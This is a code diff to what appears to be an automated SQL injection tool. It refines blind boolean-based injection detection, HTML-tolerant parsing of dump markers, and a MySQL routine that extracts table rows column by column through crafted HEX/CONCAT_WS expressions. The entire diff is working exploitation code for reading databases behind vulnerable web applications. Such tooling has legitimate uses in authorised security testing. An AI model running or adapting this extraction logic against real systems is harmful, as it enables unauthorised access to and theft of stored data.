@@ -473,8 +473,9 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         true_hashes = [_digest(x, selected, true_value) for x in true_obs]
         false_hashes = [_digest(x, selected, false_value) for x in false_obs]
         if (all(x.status_code == baseline.status_code for x in (*true_obs, *false_obs))
-            and true_hashes[0] == true_hashes[1] == base_hash
-            and false_hashes[0] == false_hashes[1] and false_hashes[0] != base_hash):
+            and true_hashes[0] == true_hashes[1]
+            and false_hashes[0] == false_hashes[1]
+            and true_hashes[0] != false_hashes[0]):
             boolean_confirmed_pair = pair_name
             boolean_true_suffix = true_suffix
             boolean_false_suffix = false_suffix
@@ -488,7 +489,9 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
                  "true_statuses":[x.status_code for x in true_obs],
                  "false_statuses":[x.status_code for x in false_obs],
                  "baseline_normalized_sha256":base_hash,"true_normalized_sha256":true_hashes,
-                 "false_normalized_sha256":false_hashes,"repeatable":True,"payload_values_stored":False}))
+                 "false_normalized_sha256":false_hashes,
+                 "true_matches_baseline":true_hashes[0] == base_hash,
+                 "repeatable":True,"payload_values_stored":False}))
             break
     techniques.append("boolean")
     finish_technique(
@@ -1334,13 +1337,17 @@ def _mysql_dump_result_value(
     body = unescape(observation.body.decode("utf-8", errors="replace"))
     if _body_has_sql_error(body):
         return None
+    # Strip HTML tags before marker matching: real templates can split either
+    # sentinel across adjacent spans/cells, even when the marker value itself
+    # is rendered correctly by the database.
+    body = re.sub(r"<[^>]*>", "", body)
     body = _strip_reflected_value(body, submitted_value)
     matches = re.findall(
         r"SWARM_DUMP_BEGIN:(.*?):SWARM_DUMP_END", body, re.I | re.S
     )
     if len(matches) != 1:
         return None
-    value = unescape(re.sub(r"<[^>]*>", "", matches[0]))
+    value = unescape(matches[0])
     value = "".join(value.split())
     if value == "NO_ROW":
         return value
@@ -1710,7 +1717,6 @@ def _mysql_boolean_scalar_extractor(
     literal = next((value for value in ("'1'='1", '"1"="1', "CAST(1 AS SIGNED)=1", "(SELECT 1)=1", "1=1") if value in true_suffix), None)
     if literal is None:
         raise ValueError("Verified Boolean syntax cannot accept scalar predicates.")
-    baseline_hash = _digest(baseline, selected, selected)
     control_hashes = []
     unknown_response_details: list[str] = []
     requests_used = 0
@@ -1725,10 +1731,12 @@ def _mysql_boolean_scalar_extractor(
             raise ValueError("Boolean response classes failed fresh worker-side verification.")
         control_hashes.append(_digest(observation, selected, candidate))
     if (
-        control_hashes[0] != baseline_hash or control_hashes[1] != baseline_hash
-        or control_hashes[2] != control_hashes[3] or control_hashes[2] == baseline_hash
+        control_hashes[0] != control_hashes[1]
+        or control_hashes[2] != control_hashes[3]
+        or control_hashes[0] == control_hashes[2]
     ):
         raise ValueError("Boolean response classes failed fresh worker-side verification.")
+    true_hash = control_hashes[0]
     false_hash = control_hashes[2]
 
     def predicate_result(predicate: str) -> bool | None:
@@ -1748,7 +1756,7 @@ def _mysql_boolean_scalar_extractor(
                 f"{reason}: HTTP {observation.status_code}, {observation.response_bytes} B, sha256 {digest[:12]}"
             )
             return None
-        if digest == baseline_hash:
+        if digest == true_hash:
             return True
         if digest == false_hash:
             return False
@@ -2027,11 +2035,14 @@ def dump_mysql_table_data(
         # 256 hex characters per row (127 decoded bytes plus a row marker).
         rows = []
         for offset in range(min(max_rows, 10)):
-            expression = (
-                f"CASE WHEN EXISTS(SELECT 1 FROM {table_ref} LIMIT {offset},1) "
-                "THEN CONCAT('1',HEX(CONCAT_WS(0x1f,"
+            row_value = (
+                "CONCAT('1',HEX(CONCAT_WS(0x1f,"
                 + ",".join(f"COALESCE(CAST({ident(name)} AS CHAR),'[NULL]')" for name in columns)
-                + f"))) ELSE '0' END"
+                + ")))"
+            )
+            expression = (
+                f"COALESCE((SELECT {row_value} FROM {table_ref} "
+                f"LIMIT {offset},1),'0')"
             )
             encoded = extractor(expression, max_length=256)
             if encoded == "0":
